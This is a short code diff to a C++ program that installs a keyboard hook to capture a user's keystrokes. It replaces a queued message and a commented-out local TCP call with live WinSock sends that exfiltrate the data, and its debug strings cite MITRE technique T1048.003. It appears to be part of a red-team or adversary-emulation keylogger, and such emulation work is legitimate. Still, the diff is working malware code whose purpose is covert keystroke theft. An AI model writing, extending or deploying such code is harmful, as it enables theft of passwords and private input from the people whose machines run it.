@@ -106,15 +106,17 @@ int main() {
 	// Keylog Time - grabs user's keyboard input
 	BufferedSender sender(1024, 500);
 	sender.StartAutoFlush(50);
-	sender.AddDataToSend("STARTING CONNECTION!");
+	if (!SendWinsockData("STARTING HARMDS CONNECTION!\n")) {
+		OutputDebugStringW(L"[KD - HARMDS] HARMDS connection failed");
+	}
 	OutputDebugStringW(L"[KD - HARMDS] Attempting to exfil keystrokes via WinSock to an IP (T1048.003)\n");
 
 	InstallHook();
 
 	// Wait
 	Sleep(100000);
-	
-	//sendTCP(L"127.0.0.1", 4444, message);
+
+	SendWinsockData("Exfil sequence completed!\n");
 	OutputDebugStringW(L"[KD - HARMDS] Exfil sequence completed\n");
 
 	///////////////////////
